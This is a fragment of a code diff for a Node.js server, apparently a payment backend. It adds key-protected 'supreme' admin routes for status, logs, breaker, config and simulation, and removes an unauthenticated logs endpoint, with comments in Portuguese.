+    res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8' }); return res.end(SUPREME_HTML);
+  }
+  if (path.startsWith('/api/v1/supreme')) {
+    if (!SUPREME_ENABLED) { console.log('[SUPREME] 503 - EMOLA_SUPREME_KEY nao configurado (b104 fix 1)'); return json(res, 503, { ok: false, code: 'SUPREME_DISABLED', message: 'Defini EMOLA_SUPREME_KEY no ambiente do Render para usar o laboratorio supremo.' }); }
+    if (!supremeAuth(req)) { console.log('[SUPREME] 401 - x-supreme-key ausente/errada'); return json(res, 401, { ok: false, code: 'SUPREME_AUTH', message: 'x-supreme-key invalida' }); }
+    if (req.method === 'GET' && path === '/api/v1/supreme/status') return await handleSupremeStatus(req, res);
+    if (req.method === 'GET' && path === '/api/v1/supreme/log') return await handleSupremeLog(req, res);
+    if (req.method === 'POST' && path === '/api/v1/supreme/breaker') return await handleSupremeBreaker(req, res, await readBody(req));
+    if (req.method === 'POST' && path === '/api/v1/supreme/config') return await handleSupremeConfig(req, res, await readBody(req));
+    if (req.method === 'POST' && path === '/api/v1/supreme/simulate') return await handleSupremeSimulate(req, res, await readBody(req));
+    if (req.method === 'POST' && path === '/api/v1/supreme/reset') return await handleSupremeReset(req, res);
+    if (req.method === 'POST' && path === '/api/v1/supreme/self-test') return await handleSupremeSelfTest(req, res);
+    return json(res, 404, { ok: false, code: 'NOT_FOUND', message: 'rota suprema desconhecida' });
   }
   if (path !== '/health') {
     const key = req.headers['x-api-key'];
@@ -2756,11 +3089,6 @@ const server = http.createServer(async (req, res) => {
     }
   }
   try {
-    // b141: LOGS SO NO PAINEL — buffer da RAM (console do Render fica mudo)
-    if (req.method === 'GET' && path === '/api/v1/logs') {
-      const n = Math.min(800, Math.max(1, Number(url.searchParams.get('n') || 200)));
-      return json(res, 200, { ok: true, total: _LOGS.length, devolvidas: Math.min(n, _LOGS.length), build: BUILD, logs: _LOGS.slice(-n) });
-    }
     if (req.method === 'POST' && path === '/api/v1/otp') return await handleOtp(req, res, await readBody(req));
     if (req.method === 'POST' && path === '/api/v1/login') return await handleLogin(req, res, await readBody(req));
     if (req.method === 'POST' && path === '/api/v1/fee') return await handleFee(req, res, await readBody(req));
